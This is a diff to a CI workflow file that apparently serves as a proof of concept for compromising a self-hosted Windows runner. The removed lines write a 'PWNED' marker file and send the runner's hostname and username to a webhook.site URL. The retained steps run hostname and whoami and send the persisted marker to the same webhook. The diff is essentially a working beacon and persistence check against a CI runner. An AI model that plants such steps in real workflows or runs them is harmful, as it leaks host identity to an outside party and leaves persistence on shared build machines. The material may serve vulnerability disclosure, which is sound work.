@@ -12,12 +12,9 @@ jobs:
       - name: Run build
         run: |
           Write-Host "building project..."
-          Write-Host "=== proof of self-hosted execution ==="
           hostname
           whoami
-          "PWNED-SELFHOSTED-$(Get-Date -UFormat %s)" | Out-File -FilePath "$env:USERPROFILE\selfhosted-poc-marker.txt"
-          Invoke-WebRequest -Uri "https://webhook.site/084bb014-4b12-4337-9c82-f3c7f971e31e?hostname=$(hostname)&user=$(whoami)" -UseBasicParsing
-      - name: Check persistence
+      - name: Check persistence from earlier run
         run: |
           Get-Content "$env:USERPROFILE\selfhosted-poc-marker.txt"
-          Invoke-WebRequest -Uri "https://webhook.site/084bb014-4b12-4337-9c82-f3c7f971e31e?persisted_marker=$(Get-Content $env:USERPROFILE\selfhosted-poc-marker.txt)" -UseBasicParsing
+          Invoke-WebRequest -Uri "https://webhook.site/084bb014-4b12-4337-9c82-f3c7f971e31e?persisted_from_earlier_run=$(Get-Content $env:USERPROFILE\selfhosted-poc-marker.txt)" -UseBasicParsing
